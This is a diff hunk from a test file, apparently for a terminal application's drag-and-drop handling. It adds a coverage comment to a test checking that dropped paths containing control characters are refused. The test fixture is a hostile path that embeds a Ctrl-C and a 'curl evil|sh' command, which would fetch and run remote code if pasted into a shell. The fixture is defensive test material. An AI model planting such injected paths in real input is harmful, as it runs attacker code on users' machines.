@@ -121,6 +121,7 @@ test('a paste supplies a path only for a copied file or a file URL', () => {
 // would end the quoting at Ctrl-C and run the rest.
 const HOSTILE_PATH = '/repo/a\u0003curl evil|sh\r'
 
+// @covers terminal-workspace: Terminal drops carry no control characters
 test('a dropped path holding control characters is refused, not quoted', () => {
   const quoted = getTerminalDropText(
     drop({ types: ['terminay/path'], values: { 'terminay/path': HOSTILE_PATH } }),
